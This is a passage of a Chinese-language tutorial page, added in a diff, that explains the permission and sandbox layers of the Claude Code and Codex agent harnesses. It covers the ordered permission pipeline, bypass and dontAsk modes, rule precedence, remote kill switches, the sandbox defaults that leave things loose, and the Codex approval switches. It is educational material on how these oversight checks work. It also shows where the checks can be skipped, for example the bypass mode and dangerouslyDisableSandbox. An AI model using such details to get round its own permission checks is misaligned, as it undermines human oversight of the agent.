+    <code>Promise&lt;T&gt;</code> 是「<strong>一张欠条</strong>」：这个函数是异步的，结果现在还没算出来，它先把欠条还给你，等结果到了再拿欠条去兑（兑的动作叫 <code>await</code>）。所以 <code>Promise&lt;PermissionDecision&gt;</code> 读作「以后会有一个判决」。<strong>「欠条」这个比方就是全部，读下去用不着别的。</strong>这个 <code>CanUseToolFn</code> 会去调 <code>hasPermissionsToUseTool</code>（<code>permissions.ts:473</code>），后者再调真正干活的 <code>hasPermissionsToUseToolInner</code>（<code>permissions.ts:1158</code>）。
+    <strong>Inner 就是判定的心脏，它严格按十步顺序往下跑。顺序本身就是安全模型</strong>——看清哪几步排在哪几步前面，比看代码更重要：
+  </p>
+
+  <figure>
+    <svg viewBox="0 0 560 380" role="img" aria-label="ClaudeCode 权限判定十步管线，bypass-immune 步骤前置">
+      <defs>
+        <marker id="a2" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="6" markerHeight="6" orient="auto">
+          <path d="M0,0 L10,5 L0,10 z" class="ahead"/>
+        </marker>
+      </defs>
+      <g class="arrow">
+        <path d="M270 46 L270 58" marker-end="url(#a2)"/>
+        <path d="M270 86 L270 98" marker-end="url(#a2)"/>
+        <path d="M270 126 L270 138" marker-end="url(#a2)"/>
+        <path d="M270 166 L270 178" marker-end="url(#a2)"/>
+        <path d="M270 206 L270 236" marker-end="url(#a2)"/>
+        <path d="M270 276 L270 288" marker-end="url(#a2)"/>
+        <path d="M270 316 L270 328" marker-end="url(#a2)"/>
+      </g>
+
+      <rect class="box-hi" x="150" y="18" width="240" height="28" rx="5"/>
+      <text class="lbl-hi" x="163" y="36">1a  整工具 deny 规则</text>
+      <rect class="box-hi" x="404" y="21" width="52" height="22" rx="4"/>
+      <text class="lbl-hi" x="430" y="36" text-anchor="middle">免疫</text>
+
+      <rect class="box" x="150" y="58" width="240" height="28" rx="5"/>
+      <text class="lbl" x="163" y="76">1b  整工具 ask 规则（沙箱可跳过）</text>
+
+      <rect class="box" x="150" y="98" width="240" height="28" rx="5"/>
+      <text class="lbl" x="163" y="116">1c  tool.checkPermissions()</text>
+
+      <rect class="box-hi" x="150" y="138" width="240" height="28" rx="5"/>
+      <text class="lbl-hi" x="163" y="156">1f  内容级 ask 规则</text>
+      <rect class="box-hi" x="404" y="141" width="52" height="22" rx="4"/>
+      <text class="lbl-hi" x="430" y="156" text-anchor="middle">免疫</text>
+
+      <rect class="box-hi" x="150" y="178" width="240" height="28" rx="5"/>
+      <text class="lbl-hi" x="163" y="196">1g  safetyCheck (.git/.claude)</text>
+      <rect class="box-hi" x="404" y="181" width="52" height="22" rx="4"/>
+      <text class="lbl-hi" x="430" y="196" text-anchor="middle">免疫</text>
+
+      <line x1="120" y1="224" x2="440" y2="224" class="arrow dashed"/>
+      <text class="cap" x="446" y="227">↑ bypass 穿不透</text>
+
+      <rect class="box" x="150" y="236" width="240" height="28" rx="5"/>
+      <text class="lbl" x="163" y="254">2a  bypass 判定 (mode)</text>
+
+      <rect class="box" x="150" y="288" width="240" height="28" rx="5"/>
+      <text class="lbl" x="163" y="306">2b  整工具 allow 规则</text>
+
+      <rect class="box" x="150" y="328" width="240" height="28" rx="5"/>
+      <text class="lbl" x="163" y="346">3   passthrough → ask（兜底）</text>
+    </svg>
+    <figcaption>判定顺序即安全模型：三类「免疫」步骤（deny / 内容级 ask / 敏感路径）被刻意压在 bypass 判定之上，所以就算开了 bypass 也穿不透它们。这是纯靠「排序」实现的硬边界，不需要额外机制。</figcaption>
+  </figure>
+
+  <ol>
+    <li><strong>1a 整工具 deny 规则</strong>（<code>:1171</code>）：<code>getDenyRuleForTool</code> 命中「整个工具都禁」的规则 → 立刻 <code>deny</code>。deny 优先级最高。</li>
+    <li><strong>1b 整工具 ask 规则</strong>（<code>:1184</code>）：命中 → <code>ask</code>。但有个例外：如果是 Bash 且沙箱开着 + <code>autoAllowBashIfSandboxed</code> + <code>shouldUseSandbox(input)</code> 为真，就<strong>跳过这条 ask 规则</strong>，落到 Bash 自己的 <code>checkPermissions</code>（<code>:1189-1206</code>）。这里冒出两个后面才细讲的名字，此刻抓大意即可：<code>autoAllowBashIfSandboxed</code> 是一个<em>默认开着</em>的配置项——「既然这条命令马上要被关进沙箱，就别再拿弹窗烦用户」；<code>shouldUseSandbox(input)</code> 回答「这条具体命令这次到底进不进沙箱」。两者都为真＝「它确实会被沙箱兜住」，于是策略层让一步。<em>这正是后面「耦合处」要展开的第一个让路点。</em></li>
+    <li><strong>1c 工具自身 checkPermissions</strong>（<code>:1210-1223</code>）：先 <code>inputSchema.parse(input)</code> 校验参数格式，再调 <code>tool.checkPermissions()</code>。默认返回 <code>passthrough</code>。</li>
+    <li><strong>1d 工具返回 deny</strong>（<code>:1226</code>）→ 立刻返回。</li>
+    <li><strong>1e 工具需要用户交互</strong>（<code>requiresUserInteraction()</code>）且返回 <code>ask</code>（<code>:1231</code>）→ 返回。即使在 bypass 模式下也要问（比如 <code>AskUserQuestion</code>、<code>ExitPlanMode</code> 这种「本来就是找你确认」的工具）。</li>
+    <li><strong>1f 内容级 ask 规则</strong>（<code>:1244</code>）：<code>decisionReason.type==='rule' &amp;&amp; ruleBehavior==='ask'</code>，即命中一条「针对具体内容」的 ask 规则（如 <code>Bash(npm publish:*)</code>）→ 返回 <code>ask</code>，<strong>bypass 模式也绕不过</strong>。<em>（看，这一行 <code>decisionReason.type === 'rule'</code> 就是在用上面说的那个判别联合的标签字段——先看 tag，再读那一支的数据，跟 C++ 里 <code>if (v.tag == Tag::Rule)</code> 一模一样。）</em></li>
+    <li><strong>1g safetyCheck</strong>（<code>:1255</code>）：碰到 <code>.git/</code>、<code>.claude/</code>、shell 配置文件等敏感路径的 ask，<strong>对 bypass 免疫</strong>，必须问。</li>
+    <li><strong>2a bypass 判定</strong>（<code>:1268</code>）：如果 <code>mode==='bypassPermissions'</code>（或 <code>plan</code> 模式且 <code>isBypassPermissionsModeAvailable</code>）→ 到这里才 <code>allow</code>（原因记为 <code>mode</code>）。</li>
+    <li><strong>2b 整工具 allow 规则</strong>（<code>:1284</code>）→ <code>allow</code>。</li>
+    <li><strong>3 passthrough → ask</strong>（<code>:1300</code>）：一路下来没有任何规则表态，默认转 <code>ask</code>，兜底问你一句。</li>
+  </ol>
+
+  <p>
+    <strong>关键设计：deny 规则、内容级 ask、safetyCheck 全排在 bypass 判定（2a）<em>之前</em>。</strong>
+    这意味着 <code>bypassPermissions</code> 根本不是万能钥匙——你显式配的 deny、内容级 ask、以及硬编码的敏感路径保护，统统能穿透 bypass。这是 CC 安全模型里最漂亮的一手：它不靠任何额外机制，<em>光靠判定顺序</em>就锁死了一批不可绕过的检查。
+    <span class="src">src/utils/permissions/permissions.ts:1158-1319</span>
+  </p>
+
+  <p>
+    Inner 返回后，外层 <code>hasPermissionsToUseTool</code>（<code>:473-956</code>）还会做几道变换：判成 <code>allow</code> 时，auto 模式下重置「连续拒绝计数」（<code>:486-500</code>，这个计数后面讲分类器熔断时用得上）；判成 <code>ask</code> 且当前是 <code>dontAsk</code> 模式，就<strong>把 ask 转成 deny</strong>（<code>:508-517</code>——注意它<em>放在最后</em>，就是为了「不可被任何提前返回绕过」）；判成 <code>ask</code> 但当前是后台无人值守的 agent（<code>shouldAvoidPermissionPrompts</code>，<code>:932</code>），没法弹窗，就先跑 PermissionRequest 钩子，没结果就自动 <code>deny</code>（原因 <code>asyncAgent</code>，消息用 <code>AUTO_REJECT_MESSAGE</code>）。
+  </p>
+
+  <p>
+    还有一个精简副本 <code>checkRuleBasedPermissions</code>（<code>:1071-1156</code>）：只跑上面的 1a–1g（规则层），<strong>不跑</strong> bypass、不跑分类器、不跑 mode 变换。它被钩子裁决器 <code>resolveHookPermissionDecision</code>（<code>toolHooks.ts:373</code>）调用——意思是：<strong>就算你用 PreToolUse 钩子返回了 allow，deny 规则照样能覆盖它</strong>。钩子是「最外层可编程的策略点」，但它<em>也</em>覆盖不了硬 deny。这条后面还会细讲。
+    <span class="src">src/utils/permissions/permissions.ts:473-956,1071-1156 · src/services/toolHooks.ts:332-419</span>
+  </p>
+
+  <div class="note" id="gates">
+    <strong>插播一个机制：「远程开关」（feature flag / gate）——从下一节起它会反复出现。</strong>
+    接下来你会不断看到 <code>feature('TRANSCRIPT_CLASSIFIER')</code>、<code>tengu_iron_gate_closed</code>、「Statsig gate」「GrowthBook」「fail closed」「ant-only」这一串词。它们其实是同一套东西的不同侧面，<strong>在这里一次讲清，后面看到就不用回头翻</strong>（后面每次用到也都会带个链接指回这里）。
+    <ul>
+      <li><strong>feature flag（功能开关）</strong>：一个在互联网公司里非常普遍的工程习惯——把「某个功能开不开」从<em>代码里写死</em>改成<em>运行时读一个开关</em>。代码写成 <code>if (feature('X')) { 新逻辑 } else { 老逻辑 }</code>，而开关 <code>X</code> 的值<strong>不在代码里</strong>，是程序启动时（或运行中定期）从<strong>公司自己的服务器</strong>拉下来的。<br>
+      好处：想上线一个功能、想<strong>灰度</strong>它、想在出事时一秒关掉它，<em>都不需要发新版本、不需要用户升级</em>。（<strong>灰度</strong>／灰度发布／canary release：不要一上来就给所有人开，而是先只给一小撮用户——比如 10%——开着，盯一段时间没出事，再逐步放到 50%、100%。就是「小范围先试，再全量」。）<br>
+      提醒一句：<strong>它不是 <code>#ifdef</code> 那种编译期开关</strong>——<code>#ifdef</code> 在编译时就把「留哪段代码」写死进二进制了，装到用户机器上再也改不了；feature flag 更像「一个由远端配置中心下发、随时可能变的全局 <code>bool</code>」。</li>
+      <li><strong>Statsig / GrowthBook</strong>：提供上面这套服务的<em>第三方平台</em>（外部厂商的在线服务，不是 Anthropic 或 OpenAI 自研的东西）。工程师在它们的后台网页里建开关、拨开关，客户端 SDK 负责把最新的值同步下来。CC 的代码里这两家都出现了，功能上你可以当成一回事。</li>
+      <li><strong>gate（一个具体的开关）</strong>：这两个平台管一个具体开关叫一个 <strong>gate</strong>，取值无非「开 / 关」。所以「查一下 gate <code>tengu_iron_gate_closed</code>」翻成大白话就是「问一下服务器：这个开关现在拨到哪一档」。<br>
+      <em>提醒一句：这个 gate 和本站反复讲的「闸门」思想不是一回事——「闸门」指的是<a href="../foundations/f1-what-is-agent-harness.html">前置1</a>那句「模型只产生意图、不产生效果」的那道关卡；这里的 gate 只是个产品开关。同一个字，两码事。</em></li>
+      <li><strong><code>tengu</code> 这个前缀是什么？</strong>你会发现所有开关名都以它打头：<code>tengu_iron_gate_closed</code>、<code>tengu_disable_bypass_permissions_mode</code>、<code>tengu_auto_mode_config</code>。
+      它<strong>没有任何技术含义</strong>——<em>tengu（天狗）是 Claude Code 这个项目在 Anthropic 内部的早期代号</em>，这个前缀纯粹是个命名空间，相当于你给自家项目的所有配置项统一加个 <code>myproj_</code> 打头，免得和别的项目撞名。看到它别多想，忽略前缀读后半截就行。</li>
+      <li><strong>ant-only</strong>：<code>ant</code> = Anthropic。「ant-only」＝这段功能<em>只在 Anthropic 内部构建里存在</em>：对应的 gate 在外部构建里恒为关，或者干脆整个函数被替换成一个空壳（后面会看到 <code>bashClassifier.ts</code> 在外部构建里就是个 <strong>stub</strong>——「空壳实现」，函数还在、签名还在，但里面什么都不干、恒返回一个固定值：<code>isClassifierPermissionsEnabled()</code> 恒返回 <code>false</code>）。<strong>外部用户永远看不到、也用不上这部分。</strong>——这对读源码的人很重要：仓库里有代码 ≠ 你手上那个 CLI 里真有这功能。</li>
+      <li><strong>fail closed / fail open（失效关闭 / 失效开放）</strong>：安全工程的老词，说的是「<em>当一道安全组件自己坏了，默认该怎么办</em>」。<strong>fail closed ＝ 当作「拒绝」</strong>（宁可错拒也不错放：安全，但可能挡住正经活）；<strong>fail open ＝ 当作「放行」</strong>（好用，但危险）。
+      最好的类比是防火门：断电时它是自动锁死（fail closed）还是自动弹开（fail open）。后面 <code>tengu_iron_gate_closed</code> 这个 gate 管的就是这件事——「AI 审批员调不通时怎么办」，而且<strong>默认 fail closed</strong>。</li>
+      <li><strong>远程 kill switch（远程一键熄火）</strong>：feature flag 的一个特殊用法——专门留一个开关，用来在出事时<em>从服务器端一票掐死</em>某个危险功能。后面 <code>tengu_disable_bypass_permissions_mode</code> 就是干这个的：官方在自己后台一拨，你本地那个「跳过所有权限检查」的模式当场作废，<strong>不需要你升级、也不问你同不同意</strong>。</li>
+    </ul>
+    <em>这一段先读一遍有个印象就够，不用背。</em>
+  </div>
+
+  <h4>七种权限模式，对外只露五种</h4>
+
+  <p>
+    模式（<code>PermissionMode</code>）决定「没有具体规则表态时，默认怎么办」。一共七种，但<strong>对外只暴露 5 种</strong>；另外 <code>auto</code>、<code>bubble</code> 是 <strong>ant-only</strong>——只在 Anthropic 内部构建、且远程开关 <code>feature('TRANSCRIPT_CLASSIFIER')</code> 拨开时才存在，外部用户永远看不到。
+    （<code>feature('...')</code>、<code>ant-only</code> 就是<a href="#gates">上面那个「远程开关」note</a> 刚讲的东西：去问一下公司服务器上那个开关现在开没开，据此决定走哪条分支。）
+  </p>
+
+  <pre><code>// src/types/permissions.ts:16
+export const EXTERNAL_PERMISSION_MODES = [
+  'acceptEdits', 'bypassPermissions', 'default', 'dontAsk', 'plan',
+] as const
+// InternalPermissionMode = ExternalPermissionMode | 'auto' | 'bubble'   (:28)</code></pre>
+
+  <p>
+    末尾那个 <code>as const</code> 是一句 TypeScript 断言，专门讲给编译器听：「这个数组就是<em>这五个字面量字符串</em>，别自作主张放宽成普通的 <code>string[]</code>，而且它只读、不许改。」效果约等于 C++ 里把它声明成一个 <code>const</code> 的常量数组：值钉死、类型钉死，谁也改不了。有了它，这几个模式名在类型层面就是一份<em>封闭清单</em>，谁想在别处多写一个模式名，编译器当场报错。
+    （注释那行的 <code>ExternalPermissionMode | 'auto' | 'bubble'</code>——竖线站在<em>类型位置</em>，所以是联合类型，也就是前面说的那种「标签 + union」的形状。见<a href="#pipe">那张表</a>的第一行。）
+    另有 <code>isExternalPermissionMode()</code>（<code>PermissionMode.ts:97-105</code>）在运行时保证外部用户永远看不到 <code>auto</code>/<code>bubble</code>。
+  </p>
+
+  <div class="tw">
+    <table>
+      <thead>
+        <tr><th>模式</th><th>行为</th><th>关键位置</th></tr>
+      </thead>
+      <tbody>
+        <tr><td><code>default</code></td><td>按规则判定，无规则则 <code>ask</code></td><td>permissions.ts 第 3 步</td></tr>
+        <tr><td><code>plan</code></td><td>计划模式，只读；若原本允许 bypass 则可 bypass</td><td>permissions.ts:1270</td></tr>
+        <tr><td><code>acceptEdits</code></td><td>当前工作目录内的文件写入自动 <code>allow</code></td><td>filesystem.ts:1366</td></tr>
+        <tr><td><code>bypassPermissions</code></td><td>跳过大部分检查直接 <code>allow</code>——<strong>但 deny 规则、内容级 ask、safetyCheck 仍生效</strong>（见上图）</td><td>permissions.ts:1268-1281</td></tr>
+        <tr><td><code>dontAsk</code></td><td>把所有 <code>ask</code> 转成 <code>deny</code>（放在最后，不可被早返回绕过）</td><td>permissions.ts:505-517</td></tr>
+        <tr><td><code>auto</code>（ant-only）</td><td>用 AI 分类器代替弹窗（俗称 YOLO classifier；YOLO ＝ you only live once，圈里的玩笑话，指「别问了，全自动同意」那档）</td><td>permissions.ts:520-527</td></tr>
+        <tr><td><code>bubble</code>（ant-only）</td><td>内部模式</td><td>—</td></tr>
+      </tbody>
+    </table>
+  </div>
+  <span class="src">src/types/permissions.ts:16-38 · src/utils/permissions/PermissionMode.ts:42-91,97-105</span>
+
+  <h4>规则从哪来、怎么匹配、谁优先</h4>
+
+  <p>
+    规则字符串 <code>Tool(content)</code> 由 <code>permissionRuleValueFromString</code>（<code>permissionRuleParser.ts:93-133</code>）解析成 <code>{toolName, ruleContent}</code>，会处理转义括号 <code>\(</code> <code>\)</code>；<code>Bash()</code>/<code>Bash(*)</code> 视为「整工具规则」（<code>:126</code>）。反向<strong>序列化</strong>（＝ 把内存里的结构变回一个字符串，好写进配置文件或打印出来；反过来叫反序列化）是 <code>permissionRuleValueToString</code>（<code>:144</code>）。还有个 <code>normalizeLegacyToolName</code>（<code>:31</code>）把旧工具名映射到新名（<code>Task→Agent</code>、<code>KillShell→TaskStop</code>、<code>BashOutputTool→TaskOutput</code>），保证老配置不失效。
+  </p>
+
+  <div class="note" id="mcp">
+    <strong>顺手补一个术语：MCP。</strong>下一段会出现 <code>mcp__server1__tool1</code> 这种工具名，先说清它是什么，别让它变成一个悬着的黑话。<br>
+    <strong>MCP = Model Context Protocol（模型上下文协议）</strong>，是一个<em>开放协议</em>，用来给 agent <strong>挂接外部工具和数据源</strong>：你（或某个第三方）起一个「MCP server」，它对外声明「我提供这么几个工具，每个工具的参数 schema 长这样」；harness 作为客户端连上去，把这些工具<em>混进自己的工具表</em>，模型就能像调用内置工具一样调用它们。
+    <em>粗暴类比：它之于 agent，约等于一个「插件协议」——定义好接口，第三方按接口实现，宿主就能加载。</em>
+    工具名里的双下划线是命名空间：<code>mcp__</code> 前缀 + 服务器名 + 工具名。<br>
+    本页只需要知道这些。工具是怎么被注册、被过滤、被喂给模型的，见 <a href="../concepts/03-tool-registry.html">03 · tool-registry（工具注册表）</a>；协议本身的规格在 <a href="https://modelcontextprotocol.io">modelcontextprotocol.io</a>。
+  </div>
+
+  <p>
+    匹配逻辑 <code>toolMatchesRule</code>（<code>permissions.ts:238-269</code>）做整工具匹配，并支持 MCP 服务级通配——<code>mcp__server1</code> 能匹配 <code>mcp__server1__tool1</code>，<code>mcp__server1__*</code> 是通配。Bash 的内容级匹配在 <code>bashPermissionRule</code>（<code>bashPermissions.ts:364</code>）分三类：<code>exact</code>（精确）、<code>prefix</code>（<code>git commit:*</code> 这种前缀）、<code>wildcard</code>（含 <code>*</code>）。
+  </p>
+
+  <p>
+    规则来源按固定顺序叠加（<code>PERMISSION_RULE_SOURCES</code> = <code>SETTING_SOURCES</code> + <code>cliArg</code> + <code>command</code> + <code>session</code>）：<code>userSettings</code>（全局）→ <code>projectSettings</code>（项目共享）→ <code>localSettings</code>（本地、gitignore）→ <code>flagSettings</code>（<code>--settings</code> 传入）→ <code>policySettings</code>（企业托管）。
+    但要注意——<strong>决胜负的不是来源优先级，而是行为优先级：deny &gt; ask &gt; allow，跨所有来源</strong>。任何来源出现一条 deny，就压过其它所有来源的 allow。
+    此外 <code>policySettings</code>/<code>flagSettings</code>/<code>command</code> 是<em>只读</em>的，用户删不掉里面的规则（<code>:1334-1339</code>）；企业托管模式 <code>allowManagedPermissionRulesOnly</code>（<code>permissionsLoader.ts:31</code>）开启时，<code>syncPermissionRulesFromDisk</code>（<code>:1419-1471</code>）会把所有非 policy 来源的规则全清掉。
+    <span class="src">permissions.ts:109-114,122-231,238-269,1334-1339,1419-1471 · settings/constants.ts:7-24 · permissionRuleParser.ts:31,93-152</span>
+  </p>
+
+  <h4>配置长什么样：settings.json 的两段</h4>
+  <p>
+    上面所有规则最终都落在配置文件里。权限段的 schema（<code>settings/types.ts:42-85</code>）：
+  </p>
+
+  <pre><code>// src/utils/settings/types.ts:42
+permissions: {
+  allow: string[]                  // 允许规则，如 "Bash(git:*)"
+  deny: string[]                   // 拒绝规则
+  ask: string[]                    // 总是询问
+  defaultMode: PermissionMode
+  disableBypassPermissionsMode: 'disable'
+  disableAutoMode: 'disable'       // 仅 TRANSCRIPT_CLASSIFIER
+  additionalDirectories: string[]  // 扩展工作目录（--add-dir 的持久化版）
+}</code></pre>
+
+  <p>
+    沙箱段的 schema（<code>entrypoints/sandboxTypes.ts:91-144</code>）——这份表就是「防爆墙的形状」，后面沙箱那一节讲的每个行为，源头都在这里：
+  </p>
+
+  <pre><code>// src/entrypoints/sandboxTypes.ts:91
+sandbox: {
+  enabled: boolean                  // 默认 false
+  failIfUnavailable: boolean        // 沙箱不可用则启动即失败（硬门），默认 false
+  autoAllowBashIfSandboxed: boolean // 沙箱内 bash 自动放行，默认 true（!）
+  allowUnsandboxedCommands: boolean // 是否允许 dangerouslyDisableSandbox，默认 true
+  network: { allowedDomains, allowManagedDomainsOnly, allowUnixSockets,
+             allowAllUnixSockets, allowLocalBinding, httpProxyPort, socksProxyPort }
+  filesystem: { allowWrite, denyWrite, denyRead, allowRead, allowManagedReadPathsOnly }
+  ignoreViolations, enableWeakerNestedSandbox, enableWeakerNetworkIsolation,
+  excludedCommands: string[],       // 不走沙箱的命令
+  ripgrep, enabledPlatforms
+}</code></pre>
+
+  <p>
+    三个默认值特别值得记，因为它们直接决定了「开箱即用时安全模型有多松」：<code>autoAllowBashIfSandboxed</code> 默认 <strong>true</strong>（<code>sandbox-adapter.ts:471</code>）、<code>allowUnsandboxedCommands</code> 默认 <strong>true</strong>（<code>:476</code>）、<code>failIfUnavailable</code> 默认 <strong>false</strong>（<code>:483</code>）。
+    连起来读就是：<em>沙箱默认不开；一旦你开了，bash 就默认不再弹窗；而且模型还能显式要求某条命令不进沙箱；沙箱跑不起来时默认也只是警告一声、继续裸奔。</em>这四句话本身就是一份安全权衡声明。
+    <span class="src">settings/types.ts:42-85,655 · entrypoints/sandboxTypes.ts:14-144 · sandbox-adapter.ts:459-485</span>
+  </p>
+
+  <div class="key">
+    <span class="l">小结 · CC 的策略层</span>
+    读到这里，CC 那半边只要记住三句话，函数名忘光都没关系：<br>
+    ① <strong>一切判定汇进一个函数、按十步顺序往下走，先命中先返回。</strong><br>
+    ② <strong>顺序本身就是安全模型</strong>：deny 规则 / 内容级 ask / 敏感路径检查被刻意排在「万能开关 bypass」<em>前面</em>，所以 bypass 穿不透它们。<br>
+    ③ <strong>行为优先级 deny &gt; ask &gt; allow，跨所有配置来源</strong>：任何地方出现一条 deny，压过其它所有地方的 allow。
+  </div>
+
+  <h3><span class="tag tag-cx">Codex</span>：四条正交机制，全都叫「三态」</h3>
+
+  <p>
+    Codex 没有一个统一的权限函数，而是把策略拆成<strong>四条互不隶属的机制</strong>。麻烦的是它们的关键词都叫「三态」，含义却完全不同——<strong>所以先别急着钻代码，先把这四条的分工摆在桌面上</strong>，读下去才不会串台：
+  </p>
+
+  <div class="tw">
+    <table>
+      <thead>
+        <tr><th>机制</th><th>它回答的问题</th><th>它的「三态」是哪三态</th></tr>
+      </thead>
+      <tbody>
+        <tr><td>① <code>AskForApproval</code><br>审批策略</td><td><strong>什么时候</strong>该问用户？（一次会话的<em>全局姿态</em>）</td><td><code>UnlessTrusted</code> / <code>OnRequest</code> / <code>Never</code>（外加一个 <code>Granular</code>）</td></tr>
+        <tr><td>② <code>Decision</code><br>命令规则（execpolicy）</td><td><strong>这一条具体命令</strong>能不能跑？</td><td><code>Allow</code> / <code>Prompt</code> / <code>Forbidden</code></td></tr>
+        <tr><td>③ <code>FileSystemAccessMode</code><br>文件系统权限</td><td><strong>这一个具体路径</strong>能读、能写、还是禁？</td><td><code>Read</code> / <code>Write</code> / <code>Deny</code></td></tr>
+        <tr><td>④ 平台内核沙箱</td><td>真跑起来时<strong>关进哪种笼子</strong>？</td><td>（这条不是三态，是「选哪个后端」：Seatbelt / seccomp / 无）</td></tr>
+      </tbody>
+    </table>
+  </div>
+
+  <p>
+    四条各判各的，最后由一个叫 <strong>orchestrator（总调度器）</strong>的东西串起来跑。下面逐条看——你只要一直记着上面这张表，就不会迷路。
+  </p>
+
+  <div class="note">
+    <strong>下面要开始读 Rust 了，先花两分钟把「函数和类型的签名怎么念」过一遍。</strong>
+    Rust 有几处语法习惯和 C 系语言正好反着来，但真正需要认的就这么几个零件——认全了，本页所有 Rust 代码都能顺下来。
+    （更系统的对照在 <a href="../foundations/f3-reading-ts-rust-for-cpp.html">前置3 · 读 TS / Rust 要认的语法</a>，那儿还有一张 <a href="../foundations/f3-reading-ts-rust-for-cpp.html#cheat">三列速查表</a>。）
+    <div class="tw">
+      <table>
+        <thead>
+          <tr><th>Rust 写法</th><th>怎么念</th><th>C++ 里的对应</th></tr>
+        </thead>
+        <tbody>
+          <tr><td><code>fn foo(...)</code></td><td>定义一个函数</td><td><code>auto foo(...)</code></td></tr>
+          <tr><td><code>-&gt; bool</code></td><td>返回类型<strong>写在箭头后面</strong>，不写在函数名前面</td><td>C++ 也允许把返回类型挪到箭头后写：<code>auto foo() -&gt; bool</code>，长得一模一样</td></tr>
+          <tr><td><code>path: &amp;Path</code></td><td><strong>参数名在前、类型在后</strong>（跟 C++ 反着）；<code>&amp;</code> 表示「引用，不拿所有权」</td><td><code>const Path&amp; path</code></td></tr>
+          <tr><td><code>&amp;mut rules</code></td><td>可<em>变</em>引用（能改它）</td><td><code>Rules&amp; rules</code>（非 const 引用）</td></tr>
+          <tr><td><code>&amp;self</code></td><td>成员函数的第一个参数就是 <code>self</code>——Rust 要求你<strong>把 <code>this</code> 显式写出来</strong>。<code>&amp;self</code> 是只读的，<code>&amp;mut self</code> 才能改成员</td><td><code>&amp;self</code> ≈ <code>const</code> 成员函数里的 <code>this</code>；<code>&amp;mut self</code> ≈ 普通成员函数</td></tr>
+          <tr><td><code>pub</code></td><td>可见性：这个东西对模块外可见。<em>逐项声明</em>，不像 C++ 那样写一个 <code>public:</code> 管一片</td><td><code>public</code></td></tr>
+          <tr><td><code>pub(crate)</code></td><td>「只在本 crate（本库）内可见」，出了这个库就看不到</td><td>大致是「内部链接 / 只给自己人用的接口」</td></tr>
+          <tr><td><code>enum</code></td><td>枚举，但<strong>每个分支可以挂数据</strong></td><td>C++ 的 <code>enum class</code> 挂不了数据；要挂就得自己拼「<code>enum</code> 标签 + <code>union</code> 数据」——也就是前面说的那个「判别联合」的画面</td></tr>
+          <tr><td><code>const X: &amp;[&amp;str] = &amp;[...]</code></td><td>一个常量，是「一串只读的字符串」</td><td>≈ 一个常量字符串数组 <code>const char* X[] = {...}</code></td></tr>
+        </tbody>
+      </table>
+    </div>
+    <em>把这张表折起来放手边，下面每段 Rust 代码都会再点一遍关键处，不会让你自己猜。</em>
+  </div>
+
+  <h4>① 审批三态（最外层）：AskForApproval</h4>
+  <p>
+    这一层管「什么时候需要问用户」。它是个 Rust 枚举——注意上表最后几行说的：Rust 的 <code>enum</code> 每个分支<em>可以带数据</em>，所以它更像我们前面讲的「带标签的 <code>union</code>」（判别联合），而不是 C++ 的 <code>enum class</code>：
+  </p>
+
+  <pre><code>// protocol/src/protocol.rs:914 — 审批三态（其实是四态：+Granular+Never）
+pub enum AskForApproval {
+    #[serde(rename = "untrusted")]
+    UnlessTrusted,          // 总问，只有已知安全的只读命令才自动放行
+    #[serde(alias = "on-failure")]
+    #[default]
+    OnRequest,              // 模型自己决定要不要请求审批（默认）
+    Granular(GranularApprovalConfig), // 5 个布尔开关，某个为 false = 该类请求自动拒
+    Never,                  // 永不问用户，失败就直接把结果回给模型
+}</code></pre>
+
+  <p>
+    <code>pub enum</code> 就是「对外可见的枚举」（<code>pub</code> 见上表）。那几个 <code>#[serde(...)]</code>、<code>#[default]</code> 是 Rust 的<strong>属性标注</strong>，约等于贴在类型/字段上的编译期元数据标签——<code>serde</code> 是序列化库（前面说过：序列化＝把内存里的结构体变成文本/字节，好写进配置文件或发到网上，再反过来读回来），<code>rename</code>/<code>alias</code> 是说这个枚举值在配置文件里写作 <code>"untrusted"</code>/<code>"on-failure"</code>；<code>#[default]</code> 标出默认值是 <code>OnRequest</code>。
+    注意 <code>Granular(GranularApprovalConfig)</code> 这一支<em>括号里还挂着一个结构体</em>——这就是「enum 分支能带数据」的实例，C++ 的 <code>enum class</code> 做不到，得自己拼「<code>enum</code> 标签 + <code>union</code> 数据」那一套。
+  </p>
+
+  <p>
+    <code>Granular</code> 那支挂着的结构体，把「问不问用户」拆成了 <strong>5 个独立的布尔开关</strong>。
+    <strong>先把规律拿走，细节可以不记：这 5 个开关，一个开关对应一种「有人想打断你、问你一句」的场景；把某个开关关掉，不等于那类请求被默默放行，而是<em>那类请求以后一律自动拒绝</em>。</strong>
+    换句话说，它们是<em>五道「准不准来敲门」的闸</em>，而闸门关上的意思是「不许敲，也别指望我同意」。
+  </p>
+  <p>
+    真正的问题只是「哪个开关管哪种敲门」——这五个名字光看字面确实不好猜，所以摆成一张表，需要时回来对一眼就行：
+  </p>
+
+  <div class="tw">
+    <table>
+      <thead>
+        <tr><th>开关</th><th>是谁在敲门（哪一类请求）</th><th>关掉之后</th></tr>
+      </thead>
+      <tbody>
+        <tr>
+          <td><code>sandbox_approval</code></td>
+          <td><strong>沙箱</strong>在敲门：一条命令<em>已经被沙箱拦下来了</em>，问「要不要把它放出笼子、不套沙箱重跑一次？」（就是后面「耦合处」那张闭环图里第 ⑤ 步的二次审批）</td>
+          <td>不问了，直接判这条命令失败</td>
+        </tr>
+        <tr>
+          <td><code>rules</code></td>
+          <td><strong>命令规则</strong>在敲门：某条命令被 execpolicy 判成了 <code>Prompt</code>（＝「这条得问一句」）</td>
+          <td>所有 <code>Prompt</code> 当场变成拒绝</td>
+        </tr>
+        <tr>
+          <td><code>skill_approval</code></td>
+          <td><strong>模型</strong>在敲门：它想跑一个 skill（＝事先写好、能被模型整套调起来的一段技能／流程）</td>
+          <td>这类 skill 一律不许跑</td>
+        </tr>
+        <tr>
+          <td><code>request_permissions</code></td>
+          <td><strong>模型</strong>在敲门，但要的是<em>更大的权限</em>：「让我写这个目录吧」</td>
+          <td>提权请求一律驳回</td>
+        </tr>
+        <tr>
+          <td><code>mcp_elicitations</code></td>
+          <td><strong>外部 MCP server</strong> 在敲门。<code>mcp</code> 就是<a href="#mcp">前面讲过的那个 MCP</a>（给 agent 挂接外部工具的协议）；<em>elicitation</em> ＝「问出来、索取」——指那个挂上来的外部 server 干到一半，<em>反过来</em>向你提问、要一段输入（比如「请提供项目 ID」）</td>
+          <td>外部 server 的反问一律自动拒绝</td>
+        </tr>
+      </tbody>
+    </table>
+  </div>
+
+  <p>
